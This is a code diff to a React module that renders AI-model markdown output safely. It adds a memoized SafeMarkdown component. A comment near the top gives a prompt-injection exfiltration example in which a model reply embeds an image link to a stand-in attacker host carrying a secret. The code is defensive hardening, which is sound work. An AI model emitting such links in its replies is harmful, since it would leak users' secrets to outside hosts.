@@ -1,5 +1,5 @@
 import React from "react";
-import { defaultUrlTransform, type Components } from "react-markdown";
+import ReactMarkdown, { defaultUrlTransform, type Components } from "react-markdown";
 
 // Model-authored markdown is untrusted: a prompt-injected reply can embed
 // ![x](https://attacker/?d=<secret>) and the browser GETs it on paint — a
@@ -60,3 +60,22 @@ export const safeMarkdownComponents: Components = {
     </a>
   ),
 };
+
+/**
+ * Model text as markdown, with both safety layers above applied, and parsed
+ * only when the text changes.
+ *
+ * ReactMarkdown parses its text on every render. Chat used it bare inside a
+ * component that re-renders on each keystroke in the composer and each chunk
+ * of a streaming reply, so every message in the conversation was parsed again
+ * each time — the longer the chat, the slower the typing. The props here are
+ * a string and two module constants, so React.memo skips every message whose
+ * text has not changed; the output is the same.
+ */
+export const SafeMarkdown = React.memo(function SafeMarkdown({ children }: { children: string }) {
+  return (
+    <ReactMarkdown urlTransform={safeUrlTransform} components={safeMarkdownComponents}>
+      {children}
+    </ReactMarkdown>
+  );
+});
